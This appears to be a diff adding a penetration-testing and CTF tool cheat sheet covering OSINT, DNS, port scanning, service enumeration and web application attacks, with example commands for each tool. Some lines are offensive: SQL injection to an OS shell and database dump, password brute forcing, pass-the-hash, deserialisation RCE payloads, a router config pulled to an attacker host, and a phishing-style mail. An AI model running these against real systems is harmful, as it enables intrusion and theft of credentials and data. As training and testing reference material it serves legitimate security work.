@@ -1,0 +1,201 @@
+# osint @@ 1. OSINT and passive recon @@ Learn about a target without touching it. In CTFs this phase is usually short (a domain name, an employee name, a leaked repo). On a real engagement it decides the scope. Start with **theHarvester**, **amass** and **subfinder**; use **sherlock** for usernames.
+theharvester @@ Emails, names, subdomains from public sources @@ theHarvester -d $DOM -b crtsh,duckduckgo -l 200
+amass @@ Deep subdomain enumeration and asset mapping. **The first run downloads several hundred MB with sudo**, even for -h @@ amass enum -d $DOM
+subfinder @@ Fast passive subdomain discovery @@ subfinder -d $DOM -silent -o subs.txt
+assetfinder @@ Quick related-domain finder @@ assetfinder -subs-only $DOM
+findomain @@ Subdomains via certificate transparency and APIs @@ findomain -t $DOM
+sublist3r @@ Older search-engine subdomain finder @@ sublist3r -d $DOM -o subs.txt
+certgraph @@ Crawls certificate alternate names to find sibling hosts @@ certgraph $DOM
+getallurls @@ Known URLs from Wayback, OTX and others (gau) @@ getallurls $DOM > urls.txt
+waybackpy @@ Wayback Machine snapshots from the CLI @@ waybackpy --url https://$DOM --known_urls
+recon-ng @@ Modular OSINT console, works like Metasploit @@ recon-ng @@ marketplace install all   # inside the console
+spiderfoot @@ Automated OSINT with a web UI @@ spiderfoot -l 127.0.0.1:5001
+maltego,maltego-teeth @@ Graph-based link analysis (GUI); Teeth adds offensive transforms @@ maltego
+maryam @@ OWASP modular OSINT framework @@ maryam
+sn0int @@ Semi-automatic OSINT framework with a package manager @@ sn0int
+osrframework @@ Username, mail, phone and domain lookups @@ usufy -n johndoe @@ mailfy -n johndoe
+sherlock @@ Finds a username across hundreds of sites @@ sherlock johndoe
+tookie-osint @@ Social-account finder @@ tookie-osint -u johndoe
+instaloader @@ Downloads public Instagram content and metadata @@ instaloader profile_name
+email2phonenumber @@ Phone number OSINT from an email address @@ email2phonenumber -h
+h8mail @@ Email breach lookup, including local dumps @@ h8mail -t user@$DOM
+emailharvester @@ Collects a domain's addresses from search engines @@ emailharvester -d $DOM
+inspy @@ LinkedIn employee and technology enumeration @@ inspy -h
+linkedin2username @@ Builds username lists from a company's LinkedIn page @@ linkedin2username -c company-name
+metagoofil @@ Finds and downloads public documents for metadata @@ metagoofil -d $DOM -t pdf,docx -l 50 -n 20 -o docs/
+goofile @@ Searches a domain for one file type @@ goofile -d $DOM -f pdf
+exiflooter @@ Finds geolocation in images at a URL or folder @@ exiflooter -i photo.jpg
+reconspider @@ OSINT on IPs, emails, sites and organisations @@ reconspider
+finalrecon @@ All-in-one web recon: headers, whois, DNS, crawl @@ finalrecon --full --url https://$DOM
+dmitry @@ Whois, subdomains, emails and ports in one go @@ dmitry -winse $DOM
+twofi @@ Wordlist from Twitter search terms (its API has changed, expect breakage) @@ twofi -h
+whois @@ Domain and IP registration data; also ships mkpasswd @@ whois $DOM
+bing-ip2hosts @@ Hostnames that share an IP, via Bing @@ bing-ip2hosts $IP
+hosthunter @@ Hostnames from IPs using certificates and more @@ hosthunter targets.txt
+gitxray @@ OSINT on GitHub repos and contributors @@ gitxray -r https://github.com/org/repo
+trufflehog @@ Finds and verifies secrets in git history @@ trufflehog git file://./repo
+gitleaks @@ Regex and entropy secret scanning of repos @@ gitleaks detect -s ./repo -v
+dumpsterdiver @@ Hunts for hardcoded secrets in large file sets @@ DumpsterDiver -p ./loot -s
+urlcrazy @@ Generates and tests typo domains @@ urlcrazy $DOM
+dnstwist @@ Look-alike domain detection @@ dnstwist -r $DOM
+zonedb @@ Offline database of public DNS zones @@ zonedb com
+
+# dns @@ 2. DNS @@ DNS often gives a CTF its virtual host names. When port 53 is open, try a zone transfer first: it costs one command and can reveal everything. Add each name you find to `/etc/hosts`.
+bind9-dnsutils @@ dig, nslookup, nsupdate: the core DNS clients @@ dig axfr @$IP $DOM @@ dig any $DOM @$IP +noall +answer
+dnsrecon @@ Standard records, AXFR, brute force, reverse ranges @@ dnsrecon -d $DOM -n $IP -t std,axfr @@ dnsrecon -r 10.10.10.0/24 -n $IP
+dnsenum @@ Records, AXFR and brute force together @@ dnsenum --dnsserver $IP -f /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt $DOM
+fierce @@ Finds non-contiguous IP space and subdomains @@ fierce --domain $DOM --dns-servers $IP
+dnsx @@ Fast bulk resolver and record prober @@ dnsx -l subs.txt -a -resp
+massdns @@ Very fast bulk resolution @@ massdns -r resolvers.txt -t A -o S subs.txt
+altdns @@ Permutes known subdomains into new guesses @@ altdns -i subs.txt -o perms.txt -w words.txt
+dnsgen @@ Same idea as altdns; pipe the result to a resolver @@ dnsgen subs.txt | massdns -r resolvers.txt -t A -o S
+dnsmap @@ Simple built-in subdomain brute forcer @@ dnsmap $DOM
+dnstracer @@ Follows the delegation chain to the source @@ dnstracer $DOM
+dnswalk @@ Zone consistency checker (note the trailing dot) @@ dnswalk $DOM.
+subjack @@ Checks for subdomain takeover @@ subjack -w subs.txt -t 50 -ssl
+hostsman @@ Edits /etc/hosts from the CLI @@ sudo hostsman -i box.htb:$IP
+
+# scan @@ 3. Host discovery and port scanning @@ The habit that matters: scan **all** TCP ports quickly, then run scripts and version detection only on what is open. Add a top-ports UDP scan in the background, because SNMP, TFTP and IKE hide there.
+nmap,ndiff @@ The reference scanner, with NSE scripts; ndiff compares two scans @@ sudo nmap -p- --min-rate 5000 -Pn -n -oA all $IP @@ sudo nmap -sCV -p 22,80,445 -oA detail $IP @@ sudo nmap -sU --top-ports 50 $IP @@ nmap --script vuln -p 445 $IP
+rustscan @@ Finds open ports in seconds, then hands over to nmap @@ rustscan -a $IP --ulimit 5000 -- -sCV
+masscan @@ Internet-speed SYN scanner; keep the rate low over a VPN @@ sudo masscan -p1-65535 --rate 1000 -e tun0 $IP
+naabu @@ Fast port scanner that chains with httpx and nuclei @@ naabu -host $IP -p - -silent
+autorecon @@ Scans, then runs the right enumerator for each service @@ sudo autorecon $IP -o results/
+legion @@ GUI that automates scanning and follow-up tools @@ sudo legion
+nmapsi4,zenmap @@ Graphical front ends for nmap @@ zenmap
+dscan @@ Wrapper that splits up large nmap jobs @@ dscan -h
+unicornscan @@ Asynchronous TCP/UDP scanner @@ sudo unicornscan -mT $IP:1-1000
+pnscan @@ Multithreaded TCP scanner @@ pnscan 10.10.10.0/24 80
+knocker @@ Basic TCP connect scanner @@ knocker -H $IP -SP 1 -EP 1024
+amap @@ Identifies services on unusual ports @@ amap -bqv $IP 8443
+netscanner @@ Terminal UI for network scanning @@ sudo netscanner
+arp-scan @@ Best discovery on a local segment @@ sudo arp-scan -I eth0 --localnet
+netdiscover @@ Active or fully passive ARP discovery @@ sudo netdiscover -i eth0 -r 192.168.1.0/24 @@ sudo netdiscover -p -i eth0
+arping @@ ARP-level ping @@ sudo arping -c 3 -I eth0 192.168.1.1
+fping @@ Ping sweep @@ fping -asgq 10.10.10.0/24
+hping3 @@ Crafts TCP/UDP/ICMP packets to test firewalls @@ sudo hping3 -S -p 80 -c 3 $IP
+nextnet @@ Finds hosts with several interfaces (pivot points) @@ nextnet 10.10.10.0/24
+nbtscan,nbtscan-unixwiz @@ NetBIOS name sweep @@ nbtscan -r 10.10.10.0/24
+p0f @@ Passive OS fingerprinting @@ sudo p0f -i eth0
+traceroute @@ Path discovery @@ traceroute -T -p 443 $IP
+0trace @@ Traceroute inside an existing TCP connection @@ sudo 0trace.sh eth0 $IP 80
+intrace @@ Same idea as 0trace, more interactive @@ sudo intrace -h $IP
+firewalk @@ Works out which ports a gateway forwards @@ sudo firewalk -S1-1024 -i eth0 $GW $IP
+fragrouter @@ Fragments traffic to test an IDS @@ fragrouter -h
+ftester @@ Firewall and IDS rule tester @@ ftest
+lbd @@ Detects load balancers @@ lbd $DOM
+ike-scan @@ Finds IPsec VPNs; aggressive mode leaks a crackable PSK hash @@ sudo ike-scan -M $IP @@ sudo ike-scan -A -Ppsk.txt $IP @@ psk-crack -d /usr/share/wordlists/rockyou.txt psk.txt
+netmask,whatmask @@ Netmask and CIDR conversion @@ netmask -c 10.0.0.0:10.0.3.255 @@ whatmask 10.0.0.0/22
+irpas @@ Old routing-protocol suite (CDP, HSRP, IGRP) @@ sudo cdp -h
+thc-ipv6 @@ IPv6 attack suite, all commands start with atk6- @@ sudo atk6-alive6 eth0 @@ atk6-dnsdict6 $DOM
+ipv6toolkit @@ IPv6 assessment tools @@ sudo scan6 -i eth0 -L
+sctpscan @@ SCTP discovery (telecom networks) @@ sctpscan -h
+ivre @@ Stores and explores scan results in a database @@ ivre help
+cisco-torch,cisco-auditing-tool,cisco-ocs @@ Legacy Cisco scanners: fingerprints and default credentials @@ cisco-torch -A $IP @@ CAT -h $IP
+cisco-global-exploiter @@ Old Cisco exploits collection @@ cge.pl
+copy-router-config,perl-cisco-copyconfig @@ Pulls a Cisco config over SNMP with a write community @@ copy-router-config.pl $IP $LHOST private
+sara @@ MikroTik RouterOS security inspector @@ sara -h
+
+# services @@ 4. Service enumeration @@ Work through open ports one by one. For each: anonymous access, default credentials, version, then known exploits. Write down every username you see, because it feeds the password phase.
+ipmitool @@ Queries server management controllers (UDP 623) @@ ipmitool -I lanplus -H $IP -U ADMIN -P ADMIN user list
+knockd @@ Port knocking client @@ knock $IP 7000 8000 9000
+etcd-client @@ Reads the Kubernetes key store (2379) @@ etcdctl --endpoints=http://$IP:2379 get / --prefix --keys-only
+netexec @@ **The** network Swiss army knife: SMB, LDAP, WinRM, MSSQL, SSH, FTP, RDP and more @@ nxc smb $IP -u '' -p '' --shares @@ nxc smb $IP -u guest -p '' --rid-brute @@ nxc smb $IP -u $U -p $P --shares @@ nxc winrm $IP -u $U -H $NTHASH
+crackmapexec @@ Predecessor of netexec; use nxc instead @@ crackmapexec smb $IP
+smbclient @@ Browse SMB shares; the package also has rpcclient @@ smbclient -L //$IP -N @@ smbclient //$IP/share -U "$U%$P" @@ rpcclient -U "" -N $IP
+smbmap @@ Share permissions, recursion and search @@ smbmap -H $IP -u $U -p $P -r
+enum4linux-ng @@ Users, groups, shares and policy from SMB/RPC @@ enum4linux-ng -A $IP
+enum4linux @@ The original version; prefer -ng @@ enum4linux -a $IP
+snaffler-ng @@ Finds credentials and sensitive files in shares @@ snaffler -h
+ridenum @@ RID cycling over a null session @@ ridenum $IP 500 2000
+polenum @@ Password policy; check it before you spray @@ polenum $U:$P@$IP
+cifs-utils @@ Mounts SMB shares @@ sudo mount -t cifs //$IP/share /mnt -o username=$U,password=$P
+samba,samba-common-bin @@ Run your own SMB server; also net, nmblookup and winexe @@ nmblookup -A $IP @@ net rpc group members "Domain Admins" -U "$U%$P" -S $IP
+snmp @@ snmpwalk and friends @@ snmpwalk -v2c -c public $IP @@ snmpwalk -v2c -c public $IP 1.3.6.1.2.1.25.4.2.1.5   # process arguments, often holds passwords
+onesixtyone @@ Community string brute force @@ onesixtyone -c /usr/share/seclists/Discovery/SNMP/snmp.txt $IP
+snmpcheck @@ Readable SNMP report @@ snmp-check $IP -c public
+snmpenum,braa @@ SNMP table dump; braa is a mass scanner @@ braa public@$IP:.1.3.6.*
+smtp-user-enum @@ Users through VRFY, EXPN or RCPT @@ smtp-user-enum -M VRFY -U users.txt -t $IP
+ismtp @@ SMTP user enumeration and relay testing @@ ismtp -h
+swaks @@ Sends test mail with full control; good for phishing-style boxes @@ swaks --to bob@$DOM --from it@$DOM --server $IP --header "Subject: hi" --body "http://$LHOST/"
+sendemail @@ Lightweight mail sender @@ sendEmail -f a@$DOM -t b@$DOM -u subj -m body -s $IP:25
+mxcheck @@ Mail server security check @@ mxcheck -h
+ident-user-enum @@ Which user owns a TCP service, through ident @@ ident-user-enum $IP 22 80 445
+tftp-hpa @@ TFTP client: no login and no listing, so guess names @@ tftp $IP -c get backup.cfg
+default-mysql-server,mariadb-client-core @@ MySQL/MariaDB server and client @@ mariadb -h $IP -u root -p --skip-ssl
+mongo-tools @@ Dump MongoDB @@ mongodump --host $IP --port 27017 -o dump/
+odat @@ Oracle: SIDs, credentials, file access, RCE @@ odat all -s $IP -p 1521
+sidguesser,oscanner,tnscmd10g @@ Older Oracle listener tools @@ sidguess -i $IP -d sids.txt @@ oscanner -s $IP @@ tnscmd10g version -h $IP
+mssqlpwner,sqsh @@ MSSQL enumeration and linked-server attacks; sqsh is a plain SQL client @@ mssqlpwner $DOM/$U:$P@$IP enumerate
+sqldict @@ Windows GUI dictionary attack for SQL Server @@ sqldict
+dbeaver @@ GUI client for almost any database @@ dbeaver
+sqlitebrowser @@ SQLite GUI @@ sqlitebrowser app.db
+mdbtools @@ Reads Access .mdb files @@ mdb-tables file.mdb @@ mdb-export file.mdb Users
+freerdp-x11 @@ RDP client, supports pass-the-hash @@ xfreerdp /v:$IP /u:$U /p:$P /cert:ignore /dynamic-resolution /drive:x,.
+rdesktop @@ Older RDP client @@ rdesktop $IP
+sslscan,sslyze,testssl.sh,tlssled @@ TLS audits; certificates also leak host names @@ sslscan $IP:443 @@ testssl https://$DOM @@ sslyze $DOM
+ssldump @@ Decodes TLS handshakes @@ sudo ssldump -i eth0 port 443
+qsslcaudit @@ Tests how TLS *clients* validate certificates @@ qsslcaudit -h
+heartleech,hb-honeypot @@ Heartbleed tester and honeypot @@ heartleech $IP --scan
+changeme @@ Default credential scanner @@ changeme $IP
+termineter @@ Smart meter (C12.18/19) testing @@ termineter
+
+# web @@ 5. Web applications @@ The most common entry point. Order of work: read the site in a proxy → fingerprint → vhosts and directories → parameters → test each input. Slow down before launching scanners; the bug is usually visible in the requests.
+burpsuite,+burp-pro @@ Main intercepting proxy: Repeater, Intruder, Decoder. A second copy is in ~/BurpSuite @@ burpsuite @@ ~/BurpSuite/BurpSuite
+caido,caido-cli @@ Modern, light alternative to Burp @@ caido
+zaproxy @@ Free proxy with a strong automatic scanner @@ zaproxy
+mitmproxy @@ Scriptable proxy in the terminal @@ mitmproxy -p 8081 @@ mitmdump -s script.py
+proxify @@ CLI proxy for capture and replay @@ proxify -o logs
+whatweb @@ Technology fingerprint @@ whatweb -a 3 $URL
+httpx-toolkit @@ Probes many hosts: status, title, tech @@ httpx-toolkit -l subs.txt -sc -title -td
+httprobe @@ Which hosts speak HTTP(S) @@ cat subs.txt | httprobe
+wafw00f @@ Identifies a WAF @@ wafw00f $URL
+wig,httprint @@ Other fingerprinting tools @@ wig $URL
+humble @@ Explains missing or weak HTTP headers @@ humble -u $URL
+ffuf @@ **Primary fuzzer**: directories, vhosts, parameters @@ ffuf -u $URL/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -ac @@ ffuf -u http://$IP/ -H "Host: FUZZ.$DOM" -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt -ac @@ ffuf -request req.txt -request-proto http -w /usr/share/seclists/Fuzzing/special-chars.txt
+feroxbuster @@ Fast **recursive** content discovery @@ feroxbuster -u $URL -x php,txt,bak -w /usr/share/seclists/Discovery/Web-Content/raft-medium-words.txt
+gobuster @@ Directory, DNS and vhost modes @@ gobuster dir -u $URL -w /usr/share/wordlists/dirb/common.txt -x php,txt @@ gobuster vhost -u http://$DOM --append-domain -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt
+dirsearch @@ Content discovery with good defaults @@ dirsearch -u $URL -e php,html
+dirb,dirbuster @@ Classic brute forcers (CLI and GUI) @@ dirb $URL
+wfuzz @@ Older flexible fuzzer @@ wfuzz -c --hc 404 -w /usr/share/wordlists/dirb/common.txt $URL/FUZZ
+arjun,paramspider @@ Finds hidden parameters; ParamSpider mines them from web archives @@ arjun -u $URL/page.php
+katana @@ Crawler that understands JavaScript @@ katana -u $URL -jc -d 3
+gospider,hakrawler,photon,colly @@ Other crawlers @@ gospider -s $URL -d 2 @@ echo $URL | hakrawler @@ photon -u $URL
+httrack @@ Mirrors a whole site @@ httrack $URL -O mirror/
+parsero,robotstxt @@ robots.txt auditing @@ parsero -u $URL
+uro,qsreplace @@ URL list clean-up and parameter replacement @@ cat urls.txt | uro | qsreplace 'PAYLOAD'
+nuclei @@ Template-based scanner for known CVEs and mistakes @@ nuclei -u $URL -severity medium,high,critical
+nikto @@ Classic server misconfiguration scan @@ nikto -h $URL
+wapiti,skipfish,uniscan,watobo @@ General web vulnerability scanners @@ wapiti -u $URL @@ skipfish -o out/ $URL
+wpscan @@ WordPress: plugins, themes, users, passwords @@ wpscan --url $URL -e ap,u --plugins-detection aggressive @@ wpscan --url $URL -U admin -P /usr/share/wordlists/rockyou.txt
+wpprobe @@ Fast, stealthier WordPress plugin detection @@ wpprobe scan -u $URL
+joomscan,cmseek @@ Joomla scanner; CMSeeK detects 180+ CMSs @@ joomscan -u $URL @@ cmseek -u $URL
+sqlmap @@ Automated SQL injection. Save the request from Burp, then feed it in @@ sqlmap -r req.txt --batch --level 3 --risk 2 @@ sqlmap -r req.txt --batch -D app -T users --dump @@ sqlmap -r req.txt --os-shell
+jsql-injection,sqlninja,sqlsus,sqlmc @@ Alternatives: GUI, MSSQL, MySQL and mass checking @@ jsql
+commix @@ OS command injection @@ commix -r req.txt --batch
+sstimap,tinja @@ Server-side template injection @@ sstimap -u "$URL/?name=test" @@ tinja url -u "$URL/?name=test"
+dalfox,xsstrike,xsser @@ XSS discovery @@ dalfox url "$URL/?q=1" @@ xsstrike -u "$URL/?q=1"
+xsrfprobe @@ CSRF audit @@ xsrfprobe -u $URL
+crlfuzz @@ CRLF injection @@ crlfuzz -u $URL
+web-cache-vulnerability-scanner @@ Web cache poisoning @@ wcvs -u $URL
+dotdotpwn @@ Path traversal fuzzer @@ dotdotpwn -m http -h $IP
+shellfire @@ Exploitation shell for LFI, RFI and command injection @@ shellfire
+padbuster @@ Padding oracle: decrypt or forge CBC cookies @@ padbuster $URL/ COOKIEVALUE 8 -cookies "auth=COOKIEVALUE" -encoding 0
+phpggc @@ PHP unserialize gadget chains @@ phpggc -l @@ phpggc -b Monolog/RCE1 system id
+davtest,cadaver @@ WebDAV: test uploads, then use as a client @@ davtest -url $URL/webdav @@ cadaver $URL/webdav
+apache-users @@ Users through Apache UserDir @@ apache-users -h $IP -l users.txt -p 80 -s 0 -e 403 -t 10
++jwt_tool @@ Tests and forges JSON Web Tokens @@ jwt_tool TOKEN -M at -t $URL -rh "Authorization: Bearer TOKEN" @@ jwt_tool TOKEN -C -d /usr/share/wordlists/rockyou.txt
++ysoserial @@ Java deserialisation payloads @@ ysoserial CommonsCollections6 "id" > p.bin
++git-dumper @@ Downloads an exposed .git folder @@ git-dumper $URL/.git/ loot-git
+jboss-autopwn @@ Old JBoss JMX console exploits @@ jboss-linux $IP 8080
+beef-xss @@ Hooks browsers through XSS @@ sudo beef-xss
+websploit @@ Small web exploitation framework @@ websploit
+hurl @@ Encode and decode URL, base64, hex @@ hURL -B "text" @@ hURL -b "dGV4dA=="
+eyewitness,gowitness,cutycapt,witnessme @@ Screenshots of many web hosts @@ gowitness scan file -f urls.txt @@ eyewitness -f urls.txt --web
+paros,webscarab,owasp-mantra-ff @@ Historic proxies and browser; Burp or Caido replace them @@ paros
+siege @@ Load testing (only on systems you own) @@ siege --help
+apache2,php,php-mysql @@ Local web server for hosting payloads or testing PHP @@ php -S 0.0.0.0:8000
+chromium @@ Browser; useful with a proxy flag @@ chromium --proxy-server=127.0.0.1:8080
+rebind @@ DNS rebinding attack server @@ sudo dns-rebind -h
+rev-proxy-grapher @@ Draws reverse-proxy topology @@ rev-proxy-grapher -h
+hexstrike-ai @@ MCP server that lets an AI client drive security tools @@ hexstrike_server --help
